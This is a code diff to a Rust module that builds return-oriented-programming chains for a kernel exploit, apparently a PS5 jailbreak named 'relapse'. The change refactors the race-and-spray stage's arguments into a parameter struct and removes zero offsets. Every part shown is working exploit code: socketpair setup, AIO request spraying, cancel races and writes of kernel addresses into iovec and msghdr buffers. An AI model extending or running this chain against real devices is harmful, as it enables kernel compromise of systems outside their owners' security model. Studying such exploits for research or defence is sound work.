@@ -6,6 +6,19 @@ use crate::rop::{AF_UNIX, AIO_REQ_SIZE, SOCK_STREAM};
 
 use super::offsets::{RelapseOffsets, RelapseTune};
 
+pub struct SprayTestParams<'a> {
+    pub group_count: usize,
+    pub group_ids_data: &'a [u8],
+    pub cancel_index: usize,
+    pub spray_fd: u64,
+    pub target_kaddr: u64,
+    pub mutex_kaddr: u64,
+    pub name: &'a str,
+    pub num_reqs: usize,
+    pub test_value: u32,
+    pub spray_count: usize,
+}
+
 /// Shared state and all stage_* builders for the relapse exploit.
 ///
 /// Each stage method builds a self-contained ROP chain that the PS5 executes,
@@ -126,7 +139,7 @@ impl RelapseStages {
         r.pop_rcx(pair_addr);
         r.call_lk(self.fw.lk.socketpair);
         r.pop_rax(0);
-        r.pop_rdi(req_buf + 0x00);
+        r.pop_rdi(req_buf);
         r.store();
         r.pop_rax(1);
         r.pop_rdi(req_buf + 0x08);
@@ -432,7 +445,7 @@ impl RelapseStages {
         r.store();
 
         r.pop_rax(0);
-        r.pop_rdi(template + 0x00);
+        r.pop_rdi(template);
         r.store();
         r.pop_rdi(template + 0x08);
         r.store();
@@ -453,7 +466,7 @@ impl RelapseStages {
         }
 
         r.pop_rax(self.kaddr(target1_rva));
-        r.pop_rdi(nodes_buf + 0x00);
+        r.pop_rdi(nodes_buf);
         r.store();
         r.pop_rax(self.kaddr(target2_rva));
         r.pop_rdi(nodes_buf + 0x08);
@@ -832,19 +845,17 @@ impl RelapseStages {
         r.build(false)
     }
 
-    pub fn stage_race_fire_spray_and_test(
-        &self,
-        group_count: usize,
-        group_ids_data: &[u8],
-        cancel_index: usize,
-        spray_fd: u64,
-        target_kaddr: u64,
-        mutex_kaddr: u64,
-        name: &str,
-        num_reqs: usize,
-        test_value: u32,
-        spray_count: usize,
-    ) -> Vec<u8> {
+    pub fn stage_race_fire_spray_and_test(&self, p: &SprayTestParams) -> Vec<u8> {
+        let group_count = p.group_count;
+        let group_ids_data = p.group_ids_data;
+        let cancel_index = p.cancel_index;
+        let spray_fd = p.spray_fd;
+        let target_kaddr = p.target_kaddr;
+        let mutex_kaddr = p.mutex_kaddr;
+        let name = p.name;
+        let num_reqs = p.num_reqs;
+        let test_value = p.test_value;
+        let spray_count = p.spray_count;
         info!(cancel_index, "Stage: race_fire_spray");
         let mut r = self.new_rop();
         self.diag_marker(&mut r, b"S:RFSP__");
@@ -865,7 +876,7 @@ impl RelapseStages {
         let iov_count = iov_size / 16;
 
         r.pop_rax(target_kaddr);
-        r.pop_rdi(iov_buf + 0x00);
+        r.pop_rdi(iov_buf);
         r.store();
         r.pop_rax(0);
         r.pop_rdi(iov_buf + 0x08);
@@ -878,7 +889,7 @@ impl RelapseStages {
         r.store();
 
         r.pop_rax(0);
-        r.pop_rdi(msghdr_buf + 0x00);
+        r.pop_rdi(msghdr_buf);
         r.store();
         r.pop_rdi(msghdr_buf + 0x08);
         r.store();
@@ -1317,7 +1328,7 @@ impl RelapseStages {
         let nst = (nst_raw & !0xF) | 8;
 
         r.pop_rax(args_addr);
-        r.pop_rdi(nst + 0x00);
+        r.pop_rdi(nst);
         r.store();
         r.pop_rax(entry);
         r.pop_rdi(nst + 0x08);
